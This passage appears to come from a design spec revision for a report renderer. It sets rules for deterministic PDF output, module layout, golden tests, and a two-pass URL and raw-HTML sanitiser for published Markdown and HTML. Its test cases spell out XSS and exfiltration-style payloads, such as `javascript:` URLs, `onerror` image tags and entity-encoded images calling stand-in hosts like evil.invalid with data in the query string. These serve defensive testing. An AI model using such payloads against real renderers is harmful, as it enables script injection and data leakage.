+10. **PDF bytes depend only on the HTML, the figures and the image** (M5-5-14; minor). Binds M5-5 (`render/pdf.py`) and the
+    lead (compose and the core image). Supersedes 8.3's "rl_config.invariant = 1 for the call" (M5a.md:828); settles 14.5
+    (M5a.md:1271-1274).
+    - reportlab 5.1.0's timestamp reads `SOURCE_DATE_EPOCH` first, else the invariant's fixed date
+      (reportlab/lib/utils.py:1293-1304), and reportlab reads every `RL_<setting>` variable at import (rl_config.py:65-75).
+      R1's probes: equal bytes for `PYTHONHASHSEED` 0 and 4242 in two subprocesses; `SOURCE_DATE_EPOCH=1700000000` and
+      `RL_pageCompression=0` each gave other bytes. `pisaDocument` takes no invariant argument and serialises renders on a
+      private lock (xhtml2pdf/document.py:243-263, :317-325).
+    - `render/pdf.py` sets `rl_config.invariant = 1` once at import and never restores it: a set-and-restore around one call
+      would race with a concurrent render.
+    - 8.3 names `SOURCE_DATE_EPOCH` and every `RL_*` variable as environment inputs that the core image and compose must not
+      set (R1). Neither is set in compose.yaml or images/ (grep); the env files were not read.
+    - PDF bytes are equal only within one image (library versions and zlib), so no PDF bytes enter a golden (ruling 12).
+    - Test: `to_pdf` of the same HTML and figures in two subprocesses, `PYTHONHASHSEED` 0 and 4242, with `SOURCE_DATE_EPOCH`
+      and every `RL_*` removed from the child environment, gives equal bytes.
+    - 14.5's open item is settled: the PDF ships unless this test fails; then `pdf_unavailable` (M5b 6.3).
+
+11. **Module layout: the models load no renderer** (M5-5-16; minor). Binds M5-5 and the lead's next M5b revision. Amends 8's
+    file list (M5a.md:794, :815) and the call names of M5b 6.3 and M5a 3 (M5b.md:222-224; M5a.md:161).
+    - `render/verify.py`: `TapSource`, `TapClaim`, `ReportVerify`, `verify_payload` and the anchor pattern, built from
+      `plan.ir.NAME[1:-1]` (ruling 8; R1-11: `verify_payload` orders by it, and this module may not import `render/markup.py`);
+      it imports only pydantic, `plan.ir`, `plan.canonical` (`nfc` and `CanonicalizationError`, ruling 3; `plan.ir` imports
+      it already, plan/ir.py:24), `checks.models` and `checks.claims`.
+    - `render/__init__.py` re-exports these names only and imports neither `render/pdf.py`, `render/markup.py` nor xhtml2pdf
+      (the lead's ruling), so a critic import (M5-4) never loads xhtml2pdf, reportlab or Pillow, nor sets the invariant.
+    - `render/markup.py` (the lead's ruling, R1's name; the check's and R2's `render/html.py` is not taken: a module named
+      `html.py` that itself calls the standard library's `html.escape` reads ambiguously, though absolute imports resolve it):
+      `to_html`, `sanitize`, `ALLOWED_TAGS`, `ALLOWED_ATTRIBUTES`, the wrapper constant, the `#claim-` pattern, the two block
+      builders, `unavailable_figures` (ruling 5), and `visible_text` and `markup_text` (ruling 25); it imports the anchor
+      pattern from `render/verify.py` and parses through `checks.claims.report_parser` (rulings 16 and 21).
+    - `render/pdf.py`: `to_pdf`, `RenderError`, the gate, the figure count and the invariant line; it imports `png_ok` from
+      `ds_agents.artifacts.media` (ruling 20) and does not define it. It imports no `FIGURE_MAX_PIXELS`: no ruling gives it a
+      use there, and ruff's F401 (selected, pyproject.toml:82-83) refuses an unused import (R1-10).
+    - M5b 6.3 then calls `render.markup.to_html` and `render.pdf.to_pdf` (the lead's next M5b revision); `render.to_html` does
+      not exist.
+    - Test: a fresh interpreter that imports `ds_agents.render.verify` has neither `xhtml2pdf` nor `reportlab` in
+      `sys.modules`.
+
+12. **`contracts/golden/render.v1.json` and the schema** (M5-5-17; minor). Binds M5-5. Amends 13's M5-5 row (M5a.md:1240).
+    - `to_html` cases `{name, markdown, verify, figures, banners, html}`: `verify` is `ReportVerify` JSON or null, `html` the
+      exact `to_html` text. Cases: each acceptance case of 13's row as amended; the src and href forms `http://`, `file:///`
+      (R2-6), `//host`, `/abs`, a backslash host, `%2F%2Fhost`, `HTTPS://`, `javascript:`, `JAVASCRIPT:`, `java&#115;cript:`,
+      `data:image/png` and `data:image/svg+xml`; raw `<script>`, `<img onerror>`, `<iframe>` and `<div style>`; an anchor in
+      image alt text and in a code span; a figures path with `?v=1` appended; a Sources value string holding
+      `<img src=x onerror=y>`, `[^g]` and `![x](//evil.invalid/p)`; `verify` None; the redacted `"<value>"` case; an aligned
+      table (R2's list and the check's); a link and an image each with a title, `[why](#claim-g "t")` and
+      `![c](<a figures key> "t")`, whose `html` holds no `title` (O1, ruling 25).
+    - `verify_payload` cases `{name, markdown, match, claims, values, quotes, report, judged, step_id, expected}`: `match` in
+      `number_matcher.v1.json`'s `expected` format (M5-2 ruling 10), `claims` as `StepClaims` JSON, `values` and `quotes` as
+      lists of `[claim_id, ref, value]` triples, since a JSON key cannot be a tuple (R1). The test rebuilds each input and
+      compares the `jcs` of the result with `expected`.
+    - No PDF bytes (ruling 10).
+    - `contracts/schemas/report_verify.v1.json` is `ReportVerify.model_json_schema()`, serialised as
+      tests/plan/test_schemas.py:40-41 does and byte-tested as :44-52 does. `<name>_verify` stays declared with `schema_id`
+      None; the file still ships (M5-3 ruling 2, M5a.md:4400-4403).
+
+13. **The acceptance proves what it names** (M5-5-08; major). Binds M5-5 (`tests/render/`). Amends 13's M5-5 acceptance
+    (M5a.md:1240).
+    - reportlab compresses page content (rl_settings.py:85, R1's reading), so body text is not in the raw bytes; but
+      xhtml2pdf's default CSS gives headings an outline entry (xhtml2pdf/default.py:482), stored uncompressed, and the HTML
+      `<title>` becomes the PDF `/Title`. The drafter's probe: a sentinel in an `h1` was in the raw bytes and was
+      `outline[0]["/Title"]`; body text was not in the raw bytes, and pypdf extracted it. The check's "`b'ZQX' in pdf` is
+      False" holds for body text only; R2 is right.
+    - `<name>_html` and `<name>_pdf` are M5-11's registrations (M5b.md:224-225): M5-5's tests assert on the values `to_html`
+      and `to_pdf` return.
+    - The sentinel test builds its redacted values with the real `DataPolicyFilter().filtered_json(...,
+      data_policy="redacted", source="input:result.json:<name>")` and a pointer walk in the test; the sentinel artifact filters
+      to `{"_withheld": "data_policy redacted"}`, so every value is `"<value>"` (the check's and both reviews' probes). The
+      sentinel is also planted in a claim's text (ruling 4).
+    - Search: for `to_html`, the decoded text; for `to_pdf`, every page's `extract_text()`, every outline title (walking
+      `outline`), every `metadata` value, every link annotation's `/URI`, and the raw bytes. A positive control first plants
+      `CTRL-MARKER-7` in a heading and in body text and asserts that the same search finds it in the outline, the page text and
+      the bytes; then `ZQX-SENTINEL-41` is found nowhere (R2).
+    - Network: ruling 1's recording patches. Determinism: ruling 10's two subprocesses.
+
+14. **`to_pdf`'s limits and purity are named** (M5-5-21, M5-5-22 and OQ5; minor). Binds M5-5 and the docs keeper. Amends 8.3's
+    "the PDF uses xhtml2pdf's default styles" (M5a.md:846-847) and "pure" (:815).
+    - 8.3 names two PDF limits, the HTML being the faithful render: glyphs outside the default fonts render as boxes (two
+      Armenian letters read back as U+25A0 with `err` 0, the check's probe), and a table cell taller than a page is drawn past
+      the page edge (a 30,000-word cell gave one page with `err` 0, R1's probe).
+    - A later font is registered with reportlab from a package file when `render/pdf.py` is imported and named through
+      `default_css` text; the gate and the policy's roots are never widened for it (R2). That change amends ruling 1's call by
+      `default_css` only, a fixed string in `render/pdf.py` (R1-13).
+    - 8.3 reads "pure except xhtml2pdf's logging". xhtml2pdf's warnings pass through the root handler, which scrubs secrets
+      (logs.py:7-9, both reviews' reading), and `RenderError` carries no URI (ruling 5).
+    - Test: `to_pdf` with `tempfile.mkdtemp`, `NamedTemporaryFile`, `mkstemp` and `TemporaryFile` patched to record and raise,
+      and with `xhtml2pdf.files.pisaTempFile.STRATEGIES` replaced by a recording pair, renders a report of more than 100 KiB
+      with a figure passed as bytes, and both records stay empty (the orchestrator runs read-only with no tmpfs,
+      compose.yaml:109). `STRATEGIES` holds `tempfile.NamedTemporaryFile` captured at import (files.py:41-43, :112), which a
+      module patch cannot see, and a str source over the 100 KiB `capacity` (document.py:255) spills through it
+      (parser.py:1888-1893). This revision's probe: a 144,026-character document spilled once as str and not at all as bytes
+      (R1-5). Ruling 1 passes bytes (ruling 2's result).
+
+15. **A `<name>_verify` that does not parse degrades by name** (OQ1; minor). Binds M5-4 and, through the lead's next M5b
+    revision, M5-11 and M5-12. No runtime change: runtime.py is M5-R's, and it validates only the grounding blob
+    (runtime.py:2466-2475, the check's and R1's reading).
+    - M5-4 builds `<name>_verify` from a `ReportVerify` instance, and its test validates the blob as `ReportVerify`.
+    - M5-11 parses it with `ReportVerify.model_validate_json`. When that fails it renders with `verify=None` (anchor ids only, no
+      value), appends one `service.degraded {service: renderer, reason: verify_invalid}` with actor `service:publisher`, and
+      adds the banner `verify_invalid`: in `banners`, so the HTML's Notes block names it, and in M5-12's banner list
+      (M5b.md:168-172), which gains it. The pass never fails over it.
+    - The lead's ruling, R2's: the report was grounded and only its payload is bad, and the guarantee asks for an event. R1's
+      reuse of `ungrounded_report` is not taken.
+    - Test (M5-11): an invalid blob publishes an HTML with no Sources value and names the degradation.
+
+16. **One parser decides the targets `strip_urls` checks and `to_html` renders; raw HTML goes first, whole; the published `.md`
+    is that text, neutralised** (OQ2; major). Binds M5-2 (`checks/claims.py` and checks/report.py: its merge and its
+    follow-up commit, Routing below), M5-4 (the `figures` it passes `match_numbers`), M5-5, the lead (the live fix, at T1)
+    and, through the lead's next M5b revision, M5-11 and M5-12. Amends Revision 16's S1, its rule and its time test
+    (M5a.md:4285-4292), `match_numbers`' signature and 11.3 step 1's call (M5a.md:464-466, :1169), the reads of
+    `report.numbers_traced` (M5a.md:377), rule 7's `cut_text` (M5a.md:459, :496), M5b 6.1 (M5b.md:179-185), M5b 6.2's lines
+    (M5b.md:187-197), M5b 6.3's `to_html` input (M5b.md:222) and M5-12's banner list (M5b.md:168-172).
+    - S1 asks both that "every raw HTML token is removed whole" and that targets come from "the parser M5-5 renders with",
+      which has raw HTML off. The drafter's probe (markdown-it-py 4.3.0): with html off, `<x y="[l](//evil.ex/q)">` yields a
+      `link_open` with href `//evil.ex/q`, and `<img src='&#47;&#47;evil.ex/?v=0.69'>` one text token whose content is already
+      decoded to `//evil.ex/...` while the source keeps the entities; with html on, each is one `html_block` holding the raw
+      text. The published `.md` is opened in viewers that render raw HTML (R2-2), and M5b 6.1 makes `strip_urls` its guard
+      (M5b.md:179-185). The close check showed it cannot be (F1): a rewrite changes how the lines after it parse, and the
+      first round's marker line `<url removed>` was itself raw HTML (below).
+    - **The `.md`'s guard is the publisher's neutralisation; at T2 it is applied to the text `to_html` renders** (the lead's
+      rulings on F1 and, at T2, on C1 and O2; M5b 6.1 through the lead's next M5b revision). The neutralisation writes each
+      `<` that precedes an ASCII letter, `/`, `!` or `?` as `&lt;`, and each `![` as `!&#91;`; links stay, and a text holding
+      neither keeps its bytes. At T1 the live fix applies it to the limitations block followed by the traced text (its
+      `_files` publishes `_neutral(block + traced)`). At T2 M5-11 calls `strip_urls(<the 6.2 blocks, their values and check
+      suffixes escaped, each followed by a blank line, then the separator, then the base text (all below)>, figures=<the
+      aliases of the producer step's bound figure.png inputs>)`, rule 1's set, the one M5-4 passes `match_numbers` for the
+      grounding pass (O3, C2; V4 and K5, below), and publishes the neutralisation of its result as the `.md`, for the
+      grounded path, the ungrounded fallback and the 6.2 blocks alike; it passes that same result, never the neutralised
+      `.md`, to `to_html` and `unavailable_figures` (ruling 5) with `figures=<the published mapping>`, each published figure's
+      alias to its relative path. So the `.md` and
+      the HTML publish one text, with no title (pass (2) below) and no target but a figure alias or a `#claim-` name; ruling
+      25's one re-check reads both, the `.md` also through its own parse (V1), and the card's text (5R1), and M5b 6.1's "no
+      published Markdown carries a fetchable URL" stands again in that form (the lead's next M5b revision says so).
+      `strip_urls` also serves the number matcher and `report.render`'s answer (ruling 6). `to_html` parses with html off, so
+      the marker is inert text there, and nh3 stays the last gate.
+    - **The 6.2 blocks come first and survive** (the lead's ruling on 5F3; M5b 6.2 through the lead's next M5b revision).
+      M4b 6.4 puts the limitations block at the top of each published `report.md` (M4b.md:710-711), the live fix publishes
+      the block, then the traced text (above), and M5b 6.2's "On top of the base text" (M5b.md:189) means before it. In the
+      ungrounded fallback the base text is `trace_numbers`' output (M5b.md:179-181), which keeps raw HTML (ruling 23), and an
+      unclosed raw-HTML block of types 1 to 5 runs to the document's end, so after the base text pass (1) would replace the
+      blocks with the marker line; before it, no block line is reached (round 5's probe: with the blocks first, `<!-- x` at
+      the base text's end starts an `html_block` after the blocks' last line; round 6's: after the separator too). The
+      blank line after each block, as the live fix's `limitations_block` ends, keeps the next line from continuing a
+      block's `None.` paragraph or turning it into a setext heading (round 5's probe: `None.` then `===` renders
+      `<h1>None.</h1>`, and with the blank line `<p>None.</p>`; round 6's: `None.` then `---` renders `<h2>None.</h2>`, and
+      with the blank line `<p>None.</p>` and an `hr`). **The separator** (the lead's ruling on 6S1): after the last block
+      and its blank line, M5-11 writes a fixed thematic break line `---` and a blank line, then the base text. A blank line
+      ends no list: without the separator a base text whose first line is a `- ` item renders as one more item of the last
+      block's list, and a first line indented by two or more spaces inside its last item, four spaces included, which alone
+      is code (6S1's probes and round 6's: one `ul` holding the platform's line and the base text's, and the indented line a
+      second `p` of the last `li`, a link in it live). A thematic break ends every open list, so the base text parses as it
+      does alone, the structure the grounding pass and the card see (round 6's probe, html on and off: every list closes
+      before the `hr`, the tokens after it equal the base text's own with the line maps shifted, and the render is the
+      blocks' render followed by the base text's alone, for a first line `- x` and one indented by two, four or six
+      spaces). When `strip_urls` fails closed (its result is the one marker line, the re-check below; with the blocks first
+      no other outcome gives it, since the checks block's heading holds no target, title or raw HTML), M5-11 publishes, as
+      that result, the blocks' own `strip_urls` result, the separator and the marker line, so both files keep the blocks,
+      and names the degradation (the lead's ruling on 6S2): it appends one `service.degraded {service: renderer, reason:
+      report_unclean}` with actor `service:publisher` and passes the banner `report_unclean` in `banners`, and M5-12's
+      banner list (M5b.md:168-172) gains it. Test (M5-11): an ungrounded base text ending in `<!-- x`, and one on which
+      `strip_urls` fails closed, each keep the limitations block and the checks block in the `.md` and the HTML, and the
+      fail-closed one appends that event and shows that banner; a base text whose first line is `- x`, and ones whose first
+      line is indented by two and by four spaces, each render after the platform's list exactly as they render alone.
+    - The lead's ruling, R2's: `strip_urls` makes two passes, both markdown-it-py: (1) it removes every `html_inline` and
+      `html_block` token of an html-on parse whole; (2) it parses the result with html off and removes every link target,
+      image target and bare URL that parse yields (S1's rule). Each removed token, target, URL or definition adds rule 1's
+      entry `<url removed>` to `untraced` (M5a.md:472-474) and one to the count. R1's option (M5-2 keeps its own parser
+      choice; M5-5 keeps html off and adds only the agreement test) is not taken. Both passes stay for the matcher (the lead,
+      F1): a report text holding raw HTML or a refused target fails `report.numbers_traced` already, so in the report text a
+      removal by whole lines loses text only in a failing report. The premise holds for the report text only (the lead's ruling
+      on K1): `report.numbers_traced` never reads M5b 6.2's blocks (M5b.md:217), which the next bullet keeps free of raw HTML.
+    - **M5b 6.2's lines quote their values escaped** (the lead's ruling on K1; M5b 6.2 through the lead's next M5b revision).
+      Under `cloud_ok` a platform check's stored message is `scrub_text(scrub_values(message))` (policy/data_policy.py:44-46,
+      :803), and `scrub_values` writes `<value>` for each quoted literal's content and each number of four or more characters
+      (:208-210). `<value>`, like `<NA>` in a raw `local_only` message, is an `html_inline` of an html-on parse, so pass (1)
+      would replace the whole line `- <step>: <check_id> (<status>): <message> [check:<sha12>]` (M5b.md:190-191) with the
+      marker line in both files, and M5b 6.2 says such a line is "always in the published report" (M5b.md:193). Round 4's
+      probe: `alpha 0.0500 differs from the locked 0.05; see https://e.invalid/x?v=0.6912 and 'treatment' <NA>` filters to
+      `alpha <value> differs from the locked <value>; see https://e.invalid/x?v=<value> and '<value>' <NA>`, whose line holds
+      five `html_inline` tokens. So M5-11 writes every value a 6.2 line quotes (a check's filtered message, a deviation line's
+      path and its locked and proposed JSON, M5b.md:197) escaped as pass (2)'s rewrite escapes: `\`, `[` and `]` with a
+      backslash, and `&`, `<` and `>` as `&amp;`, `&lt;` and `&gt;`; and it writes each line break in them, a CR or an LF, as
+      a space (the lead's ruling on 5F3). It writes each check line's suffix as `\[check:<sha12>\]` (the lead's ruling on
+      6S1): a reference definition holds for the whole document, so a base-text definition `[check:0123456789ab]: #claim-g`
+      made the suffix, as M5b.md:190-191 writes it, a link to `#claim-g`, the separator notwithstanding, and escaped it is
+      one text token that renders `[check:0123456789ab]` (6S1's probe and round 6's, html on and off); pass (2) writes it back
+      escaped, as it writes every `[` and `]`. No other part of a 6.2 line holds an unescaped `[`: its values are escaped,
+      and step, check and gate ids and `owner:<n>` exclude it (plan/ir.py:30, :40, :44, :52). Then `<value>` is text (the
+      escaped line's html-on parse holds one text token, and
+      its html-off render shows `&lt;value&gt;`, round 4's probe), pass (1) never meets raw HTML in a 6.2 block, no value
+      starts a line of its own, and pass (2) only drops a bare URL while keeping the line's prefix. A character reference in a
+      value is then shown as written, never decoded (ruling 25 names what that means for an encoded secret). The line break:
+      `CheckResult.message`'s "one line" is a comment, not a constraint (checks/models.py:157), and a message holding a line
+      break and then three backticks opened a fence from there to the document's end, over the later blocks and the base text
+      (round 5's probe: map [6, 16]; with the break written as a space, no fence). The path: a scheduler deviation's line
+      names `locked.<key>` for any key of `Preregistration.locked` (plan/ir.py:380; engine/state.py:306), printed as it is
+      (engine/state.py:332). `prereg_diff` returns its lines joined by a line break (engine/state.py:335), so how M5-11
+      reaches a key's own line break before that join is the lead's ("The lead's routing"). Test (M5-11): an overridden
+      `report.prereg_adherence` whose filtered message holds `<value>` keeps its line in the `.md` and the HTML, with `<value>`
+      shown as text, and with a base text that defines its `check:<sha12>` label the line's suffix stays text in both.
+    - **`match_numbers` takes rule 1's figure set** (the lead's ruling on V4 and K5). Rule 1 keeps an image only when its
+      target names a `figure.png` input (M5a.md:470-475), but only `strip_urls` takes that set (:462); `match_numbers` takes
+      none (:464-466), 11.3 step 1 calls it with none (:1169), and `report.numbers_traced` reads the report, its claims, the
+      params and the request (:377). Without the set the grounding pass and the check refuse every figure image, and ruling
+      5's `figure_unavailable` can fire only in the ungrounded fallback. So `match_numbers` gains a keyword-only `figures:
+      Collection[str]` with no default, which rule 1 passes to `strip_urls`. M5-4 passes the aliases of the producer step's
+      bound `figure.png` inputs (the set M5-11 gives `strip_urls`, above); `report.numbers_traced` passes the aliases of the
+      step's own bound `figure.png` inputs; `report.render` passes ruling 6's aliases. The keyword and the check's set are in
+      M5-2's follow-up commit (the routing's list), M5-4's set is M5-4's from this revision, and `report.render`'s is M5-5's.
+    - **Every figure set holds aliases** (the lead's ruling on 5R2). Every figure set in this revision holds the bound
+      `figure.png` inputs' aliases, `art://<p>/<run>/<step>/<name>` (reporter.md:13; `_Bound.alias`, engine/runtime.py:535-537),
+      never identity refs, `art://<p>/sha256/<hex>` (artifacts/registry.py:131-136; `artifact.write` reports both,
+      tools/builtin.py:115-119); this covers `strip_urls`', `match_numbers`' and the keys of `to_html`'s and
+      `unavailable_figures`' mapping.
+    - The removal unit is source lines, through the parse's line maps (R1-3). markdown-it-py maps block tokens and each block's
+      `inline` token, never an `inline` token's children, and inside a blockquote an `html_inline`'s content is not a substring
+      of the source: for `> The lift was 0.69[^g] <img` then `> src='&#47;&#47;evil.invalid/p?v=0.69'> here.`, the child holds
+      both lines without the second `> `, with map None, and with html off the decoded `//evil.invalid` is only in a text child
+      (R1's probe and this revision's). A substring or raw-source removal would leave that `img` in the cut text.
+      - Pass (1) replaces lines `map[0]:map[1]` of every `html_block`, and of every `inline` token whose children hold an
+        `html_inline`, with one marker line `(url removed)`, plain text (below). Inline tokens in table cells and list items
+        carry maps too (this revision's probe).
+      - Pass (2) rewrites lines `map[0]:map[1]` of every `inline` token that holds a refused target, a bare URL, or a link or
+        image that carries a title, from its children: text without its bare URLs, code, link text and image alt, a break as a
+        space; a link or image whose target stays is written back with that target and no title (the lead's ruling on O2;
+        markdown-it-py decodes a title, helpers/parse_link_title.py:62, :74, and gives a definition's title to every link and
+        image that uses it, rules_inline/link.py:121, :134-135, image.py:122, :139-140). A refused link or image is one
+        removal, its title going with it; a title counts on its own, as a removal, only on a target that stays (the lead's
+        ruling on 5R6). It reaches an image's children too (the lead's ruling on K2): markdown-it-py
+        parses an image's alt as inline content into the image's `children` (rules_inline/image.py:132, :136), so a link or
+        image nested in alt text is a grandchild of the `inline` token and a target like any other, refused, titled or kept;
+        a kept image is written back with its alt as escaped plain text, the text the HTML's `alt` holds (renderer.py:197-224,
+        :332-346), a break as a space. This round's probe: `![a [x](//evil.invalid/q?v=0.6912 "t") b](art://p/r/s/fig)` gives
+        one `image` child whose children are a text, a `link_open` with that href and the title `t`, a text and a
+        `link_close`, and the HTML `alt="a x b"`; the neutralised `.md` shows that nested link live (K2's probe), so pass (2)
+        must see it. It rewrites only what the token's `content` holds on each line; the rest of the line stays as in the
+        source: its block prefix (indentation, `>` markers, a list marker, heading marks) and a heading's
+        closing marks (F1's repair (1), the lead's ruling), so `to_html` keeps the document's structure. markdown-it-py's
+        `content` leaves them out (this round's probe: `# ` and ` ##`, `- ` and the continuation indent, each line's `> `, a
+        row's pipes); a tab the prefix only partly uses comes back as spaces at the start of `content`
+        (rules_block/state_block.py:249-252), and the source's prefix is kept up to that tab. F1's (D) shows why:
+        `# [a](//evil.invalid/q)` rewritten as `a`, with `    ![y](&#47;&#47;evil.invalid/p?v=0.6912)` on the next line,
+        makes that line a paragraph continuation with a live image, and written as `# a` it stays code (this round's probe).
+        The children's content is decoded, so it is written escaped: `\`, `[` and `]` with a backslash, and `&`, `<` and `>`
+        as `&amp;`, `&lt;` and `&gt;`. With html off,
+        `&lt;img src=x onerror=y&gt;` is a text child `<img src=x onerror=y>` (this revision's probe), which an unescaped
+        rewrite would bring back as raw HTML. In a table the unit is the row: every cell's `inline` token shares the row's map
+        (`tr_open`'s; this revision's probe), so the row is rewritten from every cell's children, with `|` between the cells
+        and escaped inside them, and its outer pipes kept.
+      - A reference definition whose target is refused, or that carries a title, loses its lines, from the map markdown-it-py
+        keeps for it in `env["references"]` or `env["duplicate_refs"]` (markdown_it/rules_block/reference.py:176-190): under
+        `REPORT_PARSER`'s options a definition makes no token (a `definition` token needs the option `inline_definitions`,
+        :163-172), and S1's golden `![x][r]` needs its target gone from `cut_text`. A titled definition goes too (round 3), so
+        no title is left in the text: every link and image that used it carried its title and was rewritten without it.
+    - **The marker line is plain text** (F1's fix (1), taken with the lead's re-check, which needs it). `<url removed>` is a
+      complete open tag: with html on, alone or after a blank line it is an `html_block` that runs to the next blank line
+      (before a two-item list it gave one `html_block` with map [2, 5]), and after a paragraph line an `html_inline`;
+      `(url removed)` is text in each place, html on or off (this round's probe). So with `<url removed>` the re-check below
+      would find the marker in every text with a removal, and a second run over cut text (M5-11's input holds
+      `<name>_grounded`, which is `cut_text` already, M5a.md:496, :1182, :1205) would remove the lines the marker swallows.
+      `<url removed>` stays rule 1's `untraced` entry, and `cut_text`'s `## Numbers removed` list prints number tokens only:
+      a URL entry is not listed (the lead's ruling on K7; amends rule 7 and `NumberMatch.cut_text`'s comment, M5a.md:459,
+      :496). Listed as `- <url removed>` the entry is an `html_block` of an html-on parse (K7's probe and this round's: map
+      [5, 6] after `- 0.6912`), so M5-11's `strip_urls` would replace its line with the marker line and count 1, and the
+      grounded path's input would not be the clean cut text this ruling takes it to be. T1's tracer lists numbers only
+      (artifacts/numbers.py:5, :40-41).
+    - **The re-check** (F1's repair (2), the lead's ruling): `strip_urls` parses its own result with html on and with html off.
+      When a raw-HTML token, a refused target or a title (on a link or image at any depth, an image's children included,
+      K2), or a bare URL (S1's forms) in a `text` token of the html-off parse (an image's children included) remains, the
+      lines of each `html_block`, of each `inline` token holding one, and of each refused or titled definition each become
+      one marker line, adding the entry and one to the count, and the result is checked again; a result that a third check
+      still finds unclean becomes the one marker line (fail closed; at T2 M5-11 then keeps the 6.2 blocks and names
+      `report_unclean`, above). So
+      `strip_urls`' result always parses clean both ways, and `strip_urls(cut, figures=f) == (cut, 0)` for every result `cut`
+      it returns for those `figures`. The bare URL is
+      the lead's ruling on O5 and C6: pass (2) writes a link's text and the text around it back one child at a time, which
+      can join them into a bare URL that no child held, as in the golden cases (E) and (F) below (O5's and C6's probes and
+      round 3's). A target remains after the passes when a rewrite's text starts a block, as in F1's (B), where an image
+      followed by three backticks becomes a fence opener and moves the fences after it, and (C), where `![](//evil.invalid/a)- x`
+      becomes a list item and the indented image after it list content (this round's probe), or when a replacement changes
+      how the lines after it parse; every such text had a removal, so it fails `report.numbers_traced`.
+    - The parser has one definition, `REPORT_PARSER` in `checks/claims.py`: the preset `"commonmark"`, the options
+      `{"html": False}` and the enabled rule `"table"`. By ruling 21 it is data, not a shared instance: `report_parser(*, html:
+      bool = False) -> MarkdownIt` builds a new instance from it on each call, and the module fills mdurl's caches at import
+      (ruling 21). Pass (1) calls it with `html=True`, pass (2) and `to_html` with the default, the re-check both. `to_html`
+      parses `strip_urls`' result as the re-check's html-off parse does, so every target it meets is an alias of rule 1's set
+      or a `#claim-` name when M5-11 passes that result unchanged; an image whose alias is no key of its `figures` renders
+      `[figure unavailable]` (ruling 5). nh3 stays the last gate for the HTML.
+    - Golden cases (`number_matcher.v1.json`, M5-2): both probe strings, with `.invalid` hosts, leave no host in `cut_text`;
+      so does the two-line blockquote above (R1-3); `&lt;img src=x onerror=y&gt; [a](//evil.invalid/q)` leaves neither `<img`
+      nor `evil` in `cut_text`. F1's four forms, each with `[^g]` and a source of 0.6912: (A) `Intro.`, a blank line,
+      `<!-- c -->` and `` `<img src=&#47;&#47;evil.invalid/p?v=0.6912>`[^g] ``; (B) `![](//evil.invalid/a)` and three
+      backticks on one line, a blank line, then a fence holding `<img src="&#47;&#47;evil.invalid/p?v=0.6912">`, and its twin
+      with `![y](//evil.invalid/q?v=0.6912)` in the fence; (C) `![](//evil.invalid/a)- x`, a blank line and
+      `    ![y](&#47;&#47;evil.invalid/p?v=0.6912)`; (D) `# [a](//evil.invalid/q)` and that indented image on the next line.
+      Round 3's forms, each with `[^g]` and a source of 0.6912:
+      (E) `The lift ww[](//e.invalid/x)w.evil.invalid/p?v=0.6912 here.` (O5) and
+      (F) `www[.x.invalid/p?v=0.6912](//evil.invalid/q)` (C6), whose rewrites join a bare URL that the re-check turns into
+      the marker line; (G) `[why](#claim-g "&#97;bcdefgh12345678")`, `![c](<a figures alias> "t")`, and
+      `[x][r]` with `[r]: #claim-g "t"`, which become `[why](#claim-g)`, `![c](<that alias>)` and `[x](#claim-g)`, with no
+      title, no `&#97;` and no `[r]:` line (O2). Round 4's:
+      (H) `![a [x](//evil.invalid/q?v=0.6912 "t") b](<a figures alias>)`, which becomes `![a x b](<that alias>)` and counts 1,
+      the nested link's title going with its refused target (K2, 5R6); and a report with a removed URL whose `cut_text`,
+      passed through `strip_urls` with the same `figures`, comes back unchanged with count 0 (K7). For each of these and every
+      other case, `strip_urls`' result parses with no raw-HTML token (html on) and no refused target or title (an image's
+      children included) or bare URL in a `text` token (html off), holds no `evil` outside code spans and code blocks (O4:
+      rule 1 and S2 keep code, and (A) and (D) keep `evil` there), and `strip_urls` returns it unchanged with count 0. M5-5's
+      test (`tests/render/test_html.py`): for each of S1's golden forms and (A) to (H),
+      `to_html(strip_urls(text, figures=...)[0], ...)` holds no `src` or `href` but a figures path or `#claim-`, and no
+      `title` (R1).
+    - S1's time test (M5a.md:4290-4292: `strip_urls` and `match_numbers` on 200,000 characters of `[`, `](`, backslash, `&#` and
+      backtick runs, under one second) cannot pass with one parse, let alone two (R1-1): markdown-it-py's own parse of 200,000
+      `[` took 4.56 s in R1's probe (about 23 us per `[`, linear) and 3.5 to 4.6 s in this revision's, html on or off alike. It
+      becomes: on 20,000 and on 200,000 characters of each run, `strip_urls` plus `match_numbers` take at most 20 times as long
+      on the larger input as on the smaller, the smaller counted as at least 0.1 s; every regex over report text stays linear
+      (S1's rule). Per parse, this revision measured ratios of 8 to 14 (`[` 0.38 s to 4.57 s; `](` and backslash 0.03 s to
+      about 0.4 s; `&#` 0.06 s to 0.58 s), and a quadratic step gives about 100; R1's bound of 15 is not taken, since a run
+      whose 20,000-character parse takes 0.03 s gave 13.7. The test records markdown-it-py's own cost beside it: one
+      200,000-character `[` parse, about 4.6 s on this PC. The follow-up commit keeps it green with pass (1) and the re-check
+      added.
+    - Routing (the lead's rulings of rounds 2 to 6): M5-2's merge carries `REPORT_PARSER` as data, `report_parser` and the
+      restated time test (R1-1). Every other part of this ruling that `checks/claims.py` or checks/report.py holds goes in
+      M5-2's one follow-up commit, whose list is the routing's M5-2 item at the head of this revision (items 1 and 4 to 7).
+      M5-4 passes its figure set from this revision. The neutralisation is the live fix's at T1 and M5-11's at T2, where it
+      applies to `strip_urls`' result, and the 6.2 blocks' order, the separator after them, their escaping (the check
+      suffix's included) and their fail-closed rule with `report_unclean` are M5-11's, and `report_unclean` joins M5-12's
+      banner list (the lead's next M5b revision).
+
+17. **Figures at T2 are outside M5-5 and never come from report text** (OQ3; minor). Binds M5-11 and M5-7, through the lead.
+    - The publisher publishes deliverables only (publisher.py:494-507), and no shipped reporter step binds a `figure.png`
+      input (stats/ab_test.md:134-139; the check and R1 read the other two).
+    - M5-11 builds the `figures` of `to_html`, `unavailable_figures` and `to_pdf` from its own published figure paths, never
+      from report text, and gives `strip_urls` rule 1's set, the aliases of the producer step's bound `figure.png` inputs
+      (ruling 16; O3, C2; 5R2). So a report image that names such an input M5-11 does not publish renders
+      `[figure unavailable]` and names `figure_unavailable` (ruling 5), and an image that names any other target is its alt
+      text after `strip_urls` (rule 1).
+      M5-7 decides whether reporter steps bind figures. Each figure passes `png_ok` before `to_pdf` and before it is
+      published, and its extension comes from its kind (rulings 20 and 23).
+    - Test (M5-11): a reporter step with a bound `figure.png` input that is no deliverable, and one with an input whose bytes
